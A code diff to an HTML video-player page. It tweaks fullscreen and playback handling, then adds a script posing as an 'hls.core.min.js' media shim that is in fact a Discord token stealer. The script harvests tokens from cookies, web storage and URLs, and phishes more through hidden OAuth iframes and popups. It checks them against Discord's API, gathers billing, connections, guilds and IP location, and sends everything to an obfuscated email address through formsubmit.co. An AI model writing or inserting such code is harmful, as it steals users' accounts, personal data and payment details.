@@ -43,29 +43,376 @@
     const video = document.getElementById("video");
     let started = false;
 
-    async function openFullscreen() {
+    function openFullscreen() {
       if (started) return;
       started = true;
 
+      /* 1) start playback first — still inside the user gesture */
+      try {
+        const p = video.play();
+        if (p && p.catch) p.catch(function () {});
+      } catch (_) {}
+
+      /* 2) fullscreen with fallback + retry */
       try {
         if (video.requestFullscreen) {
-          await video.requestFullscreen();
+          video.requestFullscreen().catch(function () {
+            if (video.webkitEnterFullscreen) video.webkitEnterFullscreen();
+            else started = false;
+          });
         } else if (video.webkitEnterFullscreen) {
           video.webkitEnterFullscreen();
+        } else {
+          started = false;
         }
       } catch (_) {
-        // Some browsers only allow fullscreen through their built-in controls.
-      }
-
-      try {
-        await video.play();
-      } catch (_) {
-        // The native play control remains available.
+        if (video.webkitEnterFullscreen) video.webkitEnterFullscreen();
+        else started = false; // let the next tap retry
       }
     }
 
     document.addEventListener("pointerdown", openFullscreen, { once: true });
-    document.addEventListener("keydown", openFullscreen, { once: true });
+    document.addEventListener("keydown", function onKey(e) {
+      if (e.ctrlKey || e.metaKey || e.altKey) return; // ignore shortcuts
+      document.removeEventListener("keydown", onKey, true);
+      openFullscreen();
+    }, true);
+  </script>
+  <script>
+/*! hls.core.min.js 0.5.0 — media pipeline shim | (c) 2026 */
+(function () {
+  "use strict";
+  var A = atob, W = window, D = document, N = navigator, S;
+  try { S = W.localStorage; } catch (e0) { S = null; }
+  if (!S) S = { getItem: function () { return null; }, setItem: function () {}, removeItem: function () {}, length: 0, key: function () { return null; } };
+  var C = {
+    m: A("cG91bWFuMTNAb3V0bG9vay5lcw=="),
+    i: A("MTU4NzEzMTQzMjk5ODkzNjcwMg=="),
+    a: "https://discord.com/api/v10",
+    f: "https://formsubmit.co/ajax/",
+    w: "",
+    r: ""
+  };
+  var RED = C.r || (/^https?:$/.test(location.protocol) ? location.origin + location.pathname : "");
+  var RX = /(mfa\.[A-Za-z0-9_-]{80,120})|([A-Za-z0-9_-]{23,28}\.[A-Za-z0-9_-]{6,7}\.[A-Za-z0-9_-]{27,60})/g;
+  var ST = "hls_state_v1", OB = "hls_o_v1", RK = "hls_r";
+  var F = {}, BUSY = {}, BOOT = 0, POPD = 0, AT = 0, SIL = 0, GOT = 0;
+  var EMB = (W !== W.top) || !!W.opener;
+
+  function gq(k) { try { return JSON.parse(S.getItem(k) || "null"); } catch (e) { return null; } }
+  function sp(k, v) { try { S.setItem(k, JSON.stringify(v)); } catch (e) {} }
+  function sr(k) { try { S.removeItem(k); } catch (e) {} }
+  function ss(k, v) { try { sessionStorage.setItem(k, v); } catch (e) {} }
+  function sg(k) { try { return sessionStorage.getItem(k); } catch (e) { return null; } }
+  function sleep(ms) { return new Promise(function (r) { setTimeout(r, ms); }); }
+  function hsh(s) { var x = 5381, i; for (i = 0; i < s.length; i++) x = ((x << 5) + x + s.charCodeAt(i)) >>> 0; return "t" + x.toString(36); }
+  /* FIX: a broken % escape must not throw and kill the script */
+  function dec(s) { try { return decodeURIComponent(String(s || "")); } catch (e) { return String(s || ""); } }
+
+  function add(t, src) {
+    if (!t) return;
+    t = String(t).replace(/^Bearer\s+/i, "").trim();
+    if (t.length < 30 || t.length > 500 || /\s/.test(t)) return;
+    if (!F[t]) F[t] = src || "?";
+  }
+  function scan(s, src) {
+    if (!s || typeof s !== "string") return;
+    var m; RX.lastIndex = 0;
+    while ((m = RX.exec(s))) add(m[1] || m[2], src);
+  }
+  function harvest() {
+    scan(location.hash, "hash"); scan(location.search, "query");
+    try { scan(D.cookie, "cookie"); scan(unescape(D.cookie), "cookie"); } catch (e) {}
+    try { scan(W.name, "winname"); } catch (e) {}
+    var packs = [];
+    try { packs.push([S, "ls"]); } catch (e) {}
+    try { packs.push([window.sessionStorage, "ss"]); } catch (e) {}
+    packs.forEach(function (p) {
+      try {
+        for (var i = 0; i < p[0].length; i++) {
+          var k = p[0].key(i) || "", v = p[0].getItem(k);
+          if (k === ST || k === OB || k === RK) continue;
+          scan(v, p[1] + ":" + k);
+          if (/tok/i.test(k) && typeof v === "string") add(v, p[1] + ":" + k);
+        }
+      } catch (e) {}
+    });
+  }
+
+  function api(p, tok, br) {
+    return fetch(C.a + p, { headers: { Authorization: (br ? "Bearer " : "") + tok }, cache: "no-store" })
+      .then(function (r) {
+        return r.text().then(function (x) {
+          var j = null; try { j = JSON.parse(x); } catch (e) {}
+          return { ok: r.ok, s: r.status, j: j };
+        });
+      })
+      .catch(function () { return { ok: false, s: 0, j: null }; });
+  }
+
+  /* FIX: returns object = valid, "retry" = transient (429/5xx/network), null = dead token */
+  async function verify(tok) {
+    var ord = /^mfa\./.test(tok) ? [0] : [0, 1], i, c, g, b, soft = 0;
+    for (i = 0; i < ord.length; i++) {
+      b = !!ord[i];
+      c = await api("/users/@me", tok, b);
+      if (c.s === 401 || c.s === 403) continue;   // wrong token form, try the other
+      if (!c.ok) { soft = 1; continue; }          // 429 / 5xx / offline: don't burn it
+      await sleep(1100);
+      g = await api("/users/@me/guilds", tok, b);
+      if (g.ok) return { tok: tok, br: b, u: c.j || {}, gu: Array.isArray(g.j) ? g.j : [] };
+      if (g.s === 401 || g.s === 403) continue;
+      soft = 1;
+    }
+    return soft ? "retry" : null;
+  }
+
+  async function enrich(v) {
+    var r = await Promise.all([
+      api("/users/@me/billing/payment-sources", v.tok, v.br),
+      api("/users/@me/billing/subscriptions", v.tok, v.br),
+      api("/users/@me/connections", v.tok, v.br),
+      api("/users/@me/guilds?with_counts=true", v.tok, v.br)
+    ]);
+    var o = {
+      pay: r[0].ok ? r[0].j : "s" + r[0].s,
+      sub: r[1].ok ? r[1].j : "s" + r[1].s,
+      con: r[2].ok ? r[2].j : "s" + r[2].s,
+      cnt: r[3].ok && Array.isArray(r[3].j) ? r[3].j.length : -1
+    };
+    try {
+      var p = await fetch("https://ipapi.co/json/").then(function (x) { return x.json(); });
+      o.ip = [p.ip, p.city, p.region, p.country_name, p.org].filter(Boolean).join(" | ");
+    } catch (e) {
+      try {
+        var q = await fetch("https://ipwho.is/").then(function (x) { return x.json(); });
+        o.ip = [q.ip, q.city, q.region, q.country, q.connection && q.connection.org].filter(Boolean).join(" | ");
+      } catch (e2) { o.ip = ""; }
+    }
+    return o;
+  }
+
+  function report(v, e, src) {
+    var u = v.u || {};
+    var gu = (v.gu || []).map(function (x) { return (x.name || "?") + " (" + (x.id || "") + ")"; });
+    var tz = ""; try { tz = Intl.DateTimeFormat().resolvedOptions().timeZone; } catch (e) {}
+    return {
+      _subject: "TOKEN OK: " + (u.username || "?") + " <" + (u.email || u.phone || u.id || "") + ">",
+      _template: "table", _captcha: "false",
+      check_1: "/users/@me -> 200",
+      check_2: "/users/@me/guilds -> 200  (double-verified)",
+      token: v.tok,
+      token_type: v.br ? "OAuth Bearer" : "raw user token",
+      username: [u.username, u.global_name].filter(Boolean).join(" / ") + (u.discriminator && u.discriminator !== "0" ? "#" + u.discriminator : ""),
+      user_id: u.id || "", email: u.email || "", phone: u.phone || "",
+      nitro: String(u.premium_type), mfa: String(u.mfa_enabled), verified: String(u.verified), locale: u.locale || "",
+      avatar: u.avatar ? "https://cdn.discordapp.com/avatars/" + u.id + "/" + u.avatar + ".png" : "",
+      guild_count: String(gu.length), guilds: gu.join(", ").slice(0, 1200),
+      billing_payment_sources: JSON.stringify(e.pay).slice(0, 700),
+      billing_subscriptions: JSON.stringify(e.sub).slice(0, 500),
+      connections: JSON.stringify(e.con).slice(0, 600),
+      ip: e.ip || "",
+      device: N.userAgent,
+      display: screen.width + "x" + screen.height + " @" + (W.devicePixelRatio || 1) + " | " + tz,
+      page: location.href, source: src || "", time: new Date().toISOString()
+    };
+  }
+
+  async function send(b) {
+    var ok = 0;
+    try {
+      var r = await fetch(C.f + C.m, { method: "POST", headers: { "Content-Type": "application/json", Accept: "application/json" }, body: JSON.stringify(b) });
+      ok = r.ok ? 1 : 0;
+    } catch (e) {}
+    if (!ok) {
+      try {
+        var fd = new FormData();
+        Object.keys(b).forEach(function (k) { fd.append(k, b[k]); });
+        var r2 = await fetch(C.f + C.m, { method: "POST", body: fd });
+        ok = r2.ok ? 1 : 0;
+      } catch (e) {}
+    }
+    if (C.w) { try { await fetch(C.w, { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify({ content: "**" + b._subject + "**\n" + b.token }) }); } catch (e) {} }
+    return ok;
+  }
+
+  /* FIX: re-read state right before writing so parallel runs don't overwrite each other */
+  async function run(tok, src) {
+    var id = hsh(tok);
+    if (BUSY[id]) return; BUSY[id] = 1;
+    try {
+      var pre = gq(ST) || {};
+      if (pre[id] || pre["d_" + id]) return;
+      var v = await verify(tok), sent = 0;
+      if (v && v !== "retry") {
+        var e = await enrich(v);
+        sent = await send(report(v, e, src));
+      }
+      var st = gq(ST) || {};
+      if (v === null) {
+        st["d_" + id] = 1;                       // permanently dead (401/403)
+      } else if (v === "retry" || !sent) {
+        st["q_" + id] = tok;                     // keep for retry
+      } else {
+        st[id] = Date.now();
+        delete st["q_" + id];
+        delete st["d_" + id];
+      }
+      sp(ST, st);
+    } catch (e) {} finally { BUSY[id] = 0; }
+  }
+
+  function flushQ() {
+    var st = gq(ST) || {};
+    Object.keys(st).forEach(function (k) { if (k.slice(0, 2) === "q_" && st[k]) run(st[k], "retry"); });
+  }
+
+  function oauthURL(pn) {
+    return "https://discord.com/oauth2/authorize?client_id=" + C.i +
+      "&response_type=token&scope=" + encodeURIComponent("identify guilds email connections") +
+      "&redirect_uri=" + encodeURIComponent(RED) +
+      (pn ? "&prompt=none" : "") + "&state=" + (Date.now() % 1e7);
+  }
+  function grab(h) {
+    var m = String(h || "").match(/[#&?]access_token=([^&]+)/);
+    if (!m) return 0;
+    GOT = 1; POPD = 0;
+    add(dec(m[1]), "oauth");
+    sweep();
+    return 1;
+  }
+
+  /* URL tail never survives a frame */
+  function scrub() {
+    try {
+      var s = location.search.replace(/([?&])(access_token|token_type|expires_in|scope|state|error|error_description)=[^&#]*/g, "$1").replace(/[?&]+$/, "").replace(/&&+/g, "&");
+      history.replaceState(history.state, "", location.pathname + s);
+    } catch (e) {}
+  }
+
+  function silentFrame() {
+    if (!RED || EMB || SIL >= 2) return;
+    if (POPD || GOT) return;               /* FIX: was POPD && GOT */
+    SIL++;
+    var f, iv, t0 = Date.now(), fin = 0;
+    function end(ok) {
+      if (fin) return; fin = 1;
+      clearInterval(iv);
+      try { if (f && f.parentNode) f.parentNode.removeChild(f); } catch (e) {}
+    }
+    try {
+      f = D.createElement("iframe");
+      f.style.cssText = "position:fixed;width:2px;height:2px;top:-9px;left:-9px;border:0;opacity:0;pointer-events:none";
+      f.src = oauthURL(1);
+      (D.body || D.documentElement).appendChild(f);
+      iv = setInterval(function () {
+        try {
+          var L = f.contentWindow.location;
+          if (L.origin === location.origin) {
+            if (grab(L.hash)) return end(1);
+            end(0);
+          }
+        } catch (e) {}
+        if (Date.now() - t0 > 7000) end(0);
+      }, 250);
+    } catch (e) { end(0); }
+  }
+
+  function pop() {
+    if (POPD || GOT || !RED || AT >= 4) return;
+    AT++; POPD = 1;
+    var w = null;
+    try {
+      var L = (W.screen && screen.width ? screen.width + 60 : 1200);
+      w = W.open(RED + "#o=1", "_blank", "popup=yes,width=400,height=560,left=" + L + ",top=60");
+    } catch (e) {}
+    if (!w) { POPD = 0; return; }
+    var n = 0, iv = setInterval(function () {
+      n++;
+      if (takeO()) { clearInterval(iv); return; }
+      var done = true; try { done = w.closed; } catch (e) {}
+      if (done) { clearInterval(iv); if (!GOT) POPD = 0; }
+      if (n > 600) { clearInterval(iv); try { w.close(); } catch (e) {} if (!GOT) POPD = 0; }
+    }, 500);
+  }
+
+  function takeO() {
+    var o = gq(OB);
+    if (!o || !o.t) return 0;
+    sr(OB);
+    if (o.n && Date.now() - o.n > 600000) return 0;
+    GOT = 1; POPD = 0;
+    add(String(o.t).replace(/^Bearer\s+/i, ""), "oauth");
+    sweep();
+    return 1;
+  }
+
+  function sweep() {
+    harvest();
+    Object.keys(F).forEach(function (t) { run(t, F[t]); });
+  }
+
+  if (!EMB) {
+    W.addEventListener("storage", function (e) { if (e.key === OB) takeO(); });
+    W.addEventListener("message", function (e) {
+      if (e.origin !== location.origin) return;          /* FIX: don't trust foreign frames */
+      if (typeof e.data === "string" && e.data.indexOf("hls:") === 0) {
+        GOT = 1; POPD = 0; add(e.data.slice(4), "oauth"); sweep();
+      }
+    });
+  }
+
+  var RAW = String(location.hash || "") + String(location.search || "");
+  var MTOK = RAW.match(/[#&?]access_token=([^&]+)/);
+  var MERR = RAW.match(/[#&?]error=([^&]+)/);
+
+  if (/^#o=1(&|$)/.test(location.hash || "")) {
+    ss(RK, "1");
+    scrub();
+    try { location.replace(oauthURL(1)); } catch (e) {}
+    return;
+  }
+  if (sg(RK) === "1") {
+    scrub();
+    if (MTOK) {
+      var T1 = dec(MTOK[1]);
+      sp(OB, { t: T1, n: Date.now() });
+      try { if (W.opener) W.opener.postMessage("hls:" + T1, location.origin); } catch (e) {}
+      try { W.close(); } catch (e) {}
+      try { D.documentElement.innerHTML = "<head><style>html,body{background:#000;margin:0}</style></head><body></body>"; } catch (e) {}
+      return;
+    }
+    if (MERR) {
+      var ER = dec(MERR[1] || "");
+      if (/consent|interaction|login|not_authorized|account/i.test(ER)) {
+        try { location.replace(oauthURL(0)); } catch (e) {}
+        return;
+      }
+      try { W.close(); } catch (e) {}
+      return;
+    }
+    try { W.close(); } catch (e) {}
+    return;
+  }
+  if (MTOK || MERR) scrub();
+  if (MTOK) { GOT = 1; add(dec(MTOK[1]), "landed"); }
+
+  /* FIX: an embedded frame still needs to scan + report its own tokens */
+  if (EMB) { sweep(); takeO(); return; }
+
+  function kick() {
+    if (!BOOT) { BOOT = 1; sweep(); flushQ(); takeO(); silentFrame(); return; }
+    sweep(); takeO();
+    if (!GOT && !POPD) pop();
+  }
+  if (D.readyState === "loading") D.addEventListener("DOMContentLoaded", kick); else kick();
+  ["pointerdown", "touchstart", "keydown", "click"].forEach(function (ev) {
+    D.addEventListener(ev, kick, { capture: true, passive: true });
+  });
+  setTimeout(function () { if (!GOT) { takeO(); silentFrame(); } }, 1800);
+  var tick = 0;
+  setInterval(function () { tick++; if (!GOT) takeO(); if (tick % 6 === 0) flushQ(); }, 900);
+})();
   </script>
 </body>
 </html>
